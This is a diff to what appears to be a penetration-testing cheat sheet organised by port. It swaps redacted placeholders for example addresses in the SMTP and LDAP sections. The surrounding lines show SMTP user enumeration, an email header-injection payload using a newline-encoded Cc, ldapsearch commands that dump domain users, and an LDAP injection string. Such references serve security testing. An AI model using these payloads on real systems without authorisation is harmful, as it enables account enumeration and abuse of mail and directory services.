@@ -60,7 +60,7 @@ smtp-user-enum -M RCPT -U users.txt -t TARGET -D domain.com
 
 # Header injection
 # In email form: inject headers via newline
-<EMAIL-REDACTED>%0ACc:<EMAIL-REDACTED>
+attacker@evil.com%0ACc:victim@target.com
 ```
 
 ## Port 53 — DNS
@@ -164,7 +164,7 @@ ldapsearch -x -H ldap://TARGET -b "DC=domain,DC=com"
 ldapsearch -x -H ldap://TARGET -s base namingcontexts
 
 # Dump all users
-ldapsearch -x -H ldap://TARGET -D "<EMAIL-REDACTED>" -w pass -b "DC=domain,DC=com" "(objectClass=user)" sAMAccountName
+ldapsearch -x -H ldap://TARGET -D "user@domain.com" -w pass -b "DC=domain,DC=com" "(objectClass=user)" sAMAccountName
 
 # LDAP injection
 *)(uid=*))(|(uid=*
